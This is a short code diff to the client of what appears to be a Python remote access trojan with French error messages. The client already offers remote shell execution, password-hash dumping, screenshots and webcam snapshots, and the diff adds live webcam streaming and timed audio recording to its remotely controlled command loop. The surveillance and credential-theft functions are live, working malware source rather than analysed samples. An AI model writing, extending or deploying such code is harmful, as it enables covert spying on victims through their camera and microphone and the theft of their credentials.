@@ -14,7 +14,7 @@ from common.protocol import (
     read_file_bytes,
 )
 from client.controller import get_network_config, search_file, run_shell, get_agent_help, hashdump
-from client.capture import take_screenshot, webcam_snapshot
+from client.capture import record_audio, take_screenshot, webcam_snapshot, webcam_stream
 
 
 def main() -> None:
@@ -109,9 +109,13 @@ def executive_loop():
                 except Exception as err:
                     send_message(connection, TYPE_ERROR, f"Erreur:{err}".encode(FORMAT))
             elif cmd[0] == "webcam_stream":
-                pass
-            elif cmd[0] == "record_audio":
-                pass
+                webcam_stream(connection)
+            elif len(cmd) ==2 and cmd[0] == "record_audio":
+                try:
+                    send_message(connection,TYPE_FILE,record_audio(int(cmd[1])))
+                except Exception as err:
+                    send_message(connection, TYPE_ERROR, f"Erreur:{err}".encode(FORMAT))
+
             elif cmd[0] == "":
                 send_message(connection, TYPE_TEXT, "".encode(FORMAT))
 
